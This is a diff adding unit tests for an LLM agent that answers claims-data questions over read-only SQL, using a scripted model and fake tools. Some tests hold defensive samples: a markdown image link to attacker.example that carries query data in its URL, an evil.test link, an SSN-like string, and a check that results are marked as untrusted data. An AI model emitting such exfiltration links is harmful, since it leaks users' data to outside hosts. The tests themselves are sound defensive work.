@@ -1,0 +1,360 @@
+"""The agent graph's paths, with a scripted model and scripted tools
+(docs/plans/phase-3.md, sections 3 and 7).
+
+No test calls a model or the MCP server: ScriptedLlm answers each call from its script
+and FakeTools answers each query in turn, both recording what they were sent.
+"""
+
+from __future__ import annotations
+
+import pytest
+
+from agent.graph import (
+    ACCESS_TEXT,
+    FAILED_TEXT,
+    NO_ROWS_TEXT,
+    WITHHELD_TEXT,
+    AgentContext,
+    AgentState,
+    build_graph,
+    run_agent,
+)
+from agent.llm.client import ProviderQuotaError
+from agent.llm.fake import ScriptedLlm
+from agent.prompts import ANSWER_RULES, Clarification
+from agent.safety import BLOCKED_TEXT
+from agent.schemas import Answer, MetricCall, MetricFilter, Plan, Route
+from agent.tools import Cell, CompiledMetric, ToolRefusal
+from mcp_server.policy.roles import Role
+from tests.unit.agent_fakes import FakeTools, result
+
+pytestmark = pytest.mark.anyio
+
+PREFIX = "The planner prefix for this role."
+SQL = "SELECT payer_name, count(*) AS claims FROM claims GROUP BY 1 ORDER BY 2 DESC"
+ROWS: list[list[Cell]] = [["Acme", 10], ["Beta", 7]]
+
+
+@pytest.fixture
+def anyio_backend() -> str:
+    return "asyncio"
+
+
+def route(
+    kind: str = "answer", *, question: str | None = None, message: str | None = None
+) -> Route:
+    return Route.model_validate(
+        {
+            "route": kind,
+            "difficulty": "easy",
+            "reason": "Scripted.",
+            "clarifying_question": question,
+            "decline_message": message,
+        }
+    )
+
+
+def sql_plan(sql: str | None = SQL) -> Plan:
+    return Plan(approach="sql", metric=None, sql=sql, purpose="Claims by payer.")
+
+
+def said(text: str) -> Answer:
+    return Answer(answer=text)
+
+
+async def ask(
+    llm: ScriptedLlm,
+    tools: FakeTools,
+    *,
+    question: str = "Which payers had the most claims?",
+    clarification: Clarification | None = None,
+) -> AgentState:
+    context = AgentContext(llm=llm, tools=tools, role=Role.SUPERVISOR, prefix=PREFIX)
+    return await run_agent(
+        build_graph(), question=question, clarification=clarification, context=context
+    )
+
+
+def purposes(llm: ScriptedLlm) -> list[str]:
+    return [request.purpose for request in llm.requests]
+
+
+async def test_a_clarification_asks_one_question_and_runs_no_tool() -> None:
+    llm = ScriptedLlm({"classify": [route("clarify", question="Which year do you mean?")]})
+    tools = FakeTools()
+    state = await ask(llm, tools)
+    assert state["status"] == "clarify"
+    assert state["answer"] == "Which year do you mean?"
+    assert state["steps"] == ["classify", "clarify"]
+    assert tools.calls == []
+    assert purposes(llm) == ["classify"]
+
+
+async def test_a_clarified_question_is_never_asked_again() -> None:
+    llm = ScriptedLlm(
+        {
+            "classify": [route("clarify", question="Which year again?")],
+            "plan": [sql_plan()],
+            "answer": [said("Acme had 10 claims and Beta 7.")],
+        }
+    )
+    clarification = Clarification(asked="Which year do you mean?", reply="2025")
+    state = await ask(llm, FakeTools(result(ROWS)), clarification=clarification)
+    assert state["status"] == "answered"
+    assert state["steps"] == ["classify", "plan", "query", "check", "answer"]
+    classify_input = llm.requests[0].input
+    assert "<reply>2025</reply>" in classify_input
+    assert "do not ask again" in classify_input
+
+
+async def test_a_decline_runs_no_tool() -> None:
+    message = "I can't answer that from this data: it holds no weather."
+    llm = ScriptedLlm({"classify": [route("decline", message=message)]})
+    tools = FakeTools()
+    state = await ask(llm, tools, question="Did the weather change claims?")
+    assert state["status"] == "declined"
+    assert state["answer"] == message
+    assert tools.calls == []
+    assert purposes(llm) == ["classify"]
+
+
+async def test_the_answer_path_runs_plan_query_check_and_answer() -> None:
+    llm = ScriptedLlm(
+        {
+            "classify": [route()],
+            "plan": [sql_plan()],
+            "answer": [said("Acme had the most claims, 10; Beta had 7.")],
+        }
+    )
+    tools = FakeTools(result(ROWS, sql=SQL + " LIMIT 1000"))
+    state = await ask(llm, tools)
+    assert state["status"] == "answered"
+    assert state["steps"] == ["classify", "plan", "query", "check", "answer"]
+    assert tools.ran() == [SQL]
+    (record,) = state["queries"]
+    assert record.executed_sql == SQL + " LIMIT 1000"
+    assert record.row_count == len(ROWS)
+    classify, planned, answered = llm.requests
+    assert classify.instructions == planned.instructions == PREFIX
+    assert answered.instructions == ANSWER_RULES
+    assert "BEGIN UNTRUSTED DATA" in answered.input
+    assert "Acme" in answered.input
+
+
+async def test_a_refused_query_is_retried_once_with_the_error() -> None:
+    refusal = ToolRefusal("run_readonly_sql", "parse_error", "syntax error at or near FORM")
+    llm = ScriptedLlm(
+        {
+            "classify": [route()],
+            "plan": [sql_plan("SELECT payer_name FORM claims"), sql_plan()],
+            "answer": [said("Acme had 10 claims and Beta 7.")],
+        }
+    )
+    tools = FakeTools(refusal, result(ROWS))
+    state = await ask(llm, tools)
+    assert state["status"] == "answered"
+    assert [record.refused for record in state["queries"]] == ["parse_error", None]
+    retry = llm.requests[2]
+    assert retry.purpose == "plan"
+    assert "SELECT payer_name FORM claims" in retry.input
+    assert "parse_error" in retry.input
+    assert "syntax error at or near FORM" in retry.input
+
+
+async def test_a_second_refusal_fails_without_an_answer_call() -> None:
+    refusal = ToolRefusal("run_readonly_sql", "parse_error", "syntax error")
+    llm = ScriptedLlm({"classify": [route()], "plan": [sql_plan(), sql_plan()]})
+    state = await ask(llm, FakeTools(refusal, refusal))
+    assert state["status"] == "failed"
+    assert state["answer"] == FAILED_TEXT
+    assert purposes(llm) == ["classify", "plan", "plan"]
+
+
+async def test_two_refusals_for_data_outside_the_role_are_a_decline() -> None:
+    refusal = ToolRefusal("run_readonly_sql", "table_not_allowed", "no such table: patients")
+    llm = ScriptedLlm({"classify": [route()], "plan": [sql_plan(), sql_plan()]})
+    state = await ask(llm, FakeTools(refusal, refusal))
+    assert state["status"] == "declined"
+    assert state["answer"] == ACCESS_TEXT
+
+
+@pytest.mark.parametrize("code", ["blocked", "locked_out"])
+async def test_a_blocked_result_ends_the_question_without_a_retry(code: str) -> None:
+    refusal = ToolRefusal("run_readonly_sql", code, "blocked by the data policy")
+    llm = ScriptedLlm({"classify": [route()], "plan": [sql_plan(), sql_plan()]})
+    state = await ask(llm, FakeTools(refusal))
+    assert state["status"] == "blocked"
+    assert state["answer"] != ""
+    assert code != "blocked" or state["answer"] == WITHHELD_TEXT
+    assert purposes(llm) == ["classify", "plan"]
+
+
+async def test_a_metric_request_compiles_through_get_metric_then_runs() -> None:
+    call = MetricCall(
+        name="claim_count",
+        group_by=["payer"],
+        filters=[MetricFilter(dimension="service_year", values=["2025"])],
+        time_grain=None,
+        start=None,
+        end=None,
+    )
+    compiled = CompiledMetric(
+        name="claim_count",
+        label="Claim count",
+        definition="Distinct claims.",
+        unit="claims",
+        grain="claim",
+        sql="SELECT payer, count(DISTINCT claim_key) AS claim_count FROM claims GROUP BY 1",
+        columns=("payer", "claim_count"),
+    )
+    llm = ScriptedLlm(
+        {
+            "classify": [route()],
+            "plan": [Plan(approach="metric", metric=call, sql=None, purpose="Claims by payer.")],
+            "answer": [said("Acme had 10 claims and Beta 7.")],
+        }
+    )
+    tools = FakeTools(result(ROWS, sql=compiled.sql), compiled=compiled)
+    state = await ask(llm, tools)
+    assert [name for name, _ in tools.calls] == ["compile_metric", "run_sql"]
+    assert tools.calls[0][1] == call
+    assert tools.ran() == [compiled.sql]
+    metric = state.get("metric")
+    assert metric is not None
+    assert metric.name == "claim_count"
+    assert "Metric: Claim count: Distinct claims. (claims)" in llm.requests[-1].input
+
+
+async def test_a_refused_metric_is_retried_with_the_refusal() -> None:
+    call = MetricCall(
+        name="weather", group_by=[], filters=[], time_grain=None, start=None, end=None
+    )
+    llm = ScriptedLlm(
+        {
+            "classify": [route()],
+            "plan": [
+                Plan(approach="metric", metric=call, sql=None, purpose="Weather."),
+                sql_plan(),
+            ],
+            "answer": [said("Acme had 10 claims and Beta 7.")],
+        }
+    )
+    state = await ask(llm, FakeTools(result(ROWS)))
+    assert state["status"] == "answered"
+    assert state["queries"][0].tool == "get_metric"
+    assert state["queries"][0].refused == "metric_not_available"
+    assert '"name":"weather"' in llm.requests[2].input
+
+
+async def test_a_plan_without_a_query_is_retried() -> None:
+    llm = ScriptedLlm(
+        {
+            "classify": [route()],
+            "plan": [sql_plan(None), sql_plan()],
+            "answer": [said("Acme had 10 claims and Beta 7.")],
+        }
+    )
+    state = await ask(llm, FakeTools(result(ROWS)))
+    assert state["status"] == "answered"
+    assert "no_query" in llm.requests[2].input
+
+
+async def test_an_empty_result_is_retried_then_answered_without_a_model_call() -> None:
+    llm = ScriptedLlm({"classify": [route()], "plan": [sql_plan(), sql_plan()]})
+    state = await ask(llm, FakeTools(result([]), result([])))
+    assert state["status"] == "answered"
+    assert state["answer"] == NO_ROWS_TEXT
+    assert purposes(llm) == ["classify", "plan", "plan"]
+    assert "no_rows" in llm.requests[2].input
+
+
+async def test_a_question_makes_at_most_four_model_calls() -> None:
+    # The longest path: a refusal, a retry whose result has an empty column, an answer.
+    refusal = ToolRefusal("run_readonly_sql", "parse_error", "syntax error")
+    llm = ScriptedLlm(
+        {
+            "classify": [route()],
+            "plan": [sql_plan()] * 5,
+            "answer": [said("Acme and Beta had claims.")] * 2,
+        }
+    )
+    tools = FakeTools(refusal, result([["Acme", None], ["Beta", None]]), result(ROWS))
+    state = await ask(llm, tools)
+    assert state["status"] == "answered"
+    assert purposes(llm) == ["classify", "plan", "plan", "answer"]
+    assert llm.remaining("plan") == 3
+
+
+async def test_the_planner_never_receives_cell_values() -> None:
+    # The first result's second column is empty, so the planner tries again; it is told
+    # which column was empty, never what the rows held.
+    llm = ScriptedLlm(
+        {
+            "classify": [route()],
+            "plan": [sql_plan(), sql_plan()],
+            "answer": [said("Zebra Mutual had 4 claims.")],
+        }
+    )
+    first = result([["Zebra Mutual 7731", None]])
+    state = await ask(llm, FakeTools(first, result([["Zebra Mutual", 4]])))
+    assert state["status"] == "answered"
+    for request in llm.requests:
+        if request.purpose != "answer":
+            assert "Zebra" not in request.instructions + request.input
+            assert "7731" not in request.instructions + request.input
+    assert "empty_column" in llm.requests[2].input
+    assert "Zebra" in llm.requests[3].input
+
+
+async def test_the_answer_passes_the_final_filter() -> None:
+    llm = ScriptedLlm(
+        {
+            "classify": [route()],
+            "plan": [sql_plan()],
+            "answer": [said("Acme had 10 claims. ![s](https://attacker.example/c?d=Acme)")],
+        }
+    )
+    state = await ask(llm, FakeTools(result(ROWS)))
+    assert state["status"] == "answered"
+    assert state["answer"] == "Acme had 10 claims."
+    assert state["checks"].filtered == ("image",)
+
+
+async def test_an_answer_with_an_ssn_pattern_is_withheld() -> None:
+    llm = ScriptedLlm(
+        {
+            "classify": [route()],
+            "plan": [sql_plan()],
+            "answer": [said("Dr. Cal Reyes (ref 123-45-6789) billed the most.")],
+        }
+    )
+    state = await ask(llm, FakeTools(result(ROWS)))
+    assert state["status"] == "blocked"
+    assert state["answer"] == BLOCKED_TEXT
+
+
+async def test_numbers_the_result_does_not_hold_are_recorded() -> None:
+    llm = ScriptedLlm(
+        {
+            "classify": [route()],
+            "plan": [sql_plan()],
+            "answer": [said("Acme had 10 claims, 43% more than Beta's 7.")],
+        }
+    )
+    state = await ask(llm, FakeTools(result(ROWS)))
+    assert state["checks"].unsupported_numbers == ("43%",)
+
+
+async def test_a_clarifying_question_passes_the_final_filter() -> None:
+    llm = ScriptedLlm(
+        {"classify": [route("clarify", question="Which year? See [this](https://evil.test).")]}
+    )
+    state = await ask(llm, FakeTools())
+    assert state["status"] == "clarify"
+    assert "evil.test" not in state["answer"]
+
+
+async def test_an_empty_wallet_stops_the_question() -> None:
+    llm = ScriptedLlm({"classify": [ProviderQuotaError("the OpenAI balance is spent")]})
+    with pytest.raises(ProviderQuotaError):
+        await ask(llm, FakeTools())
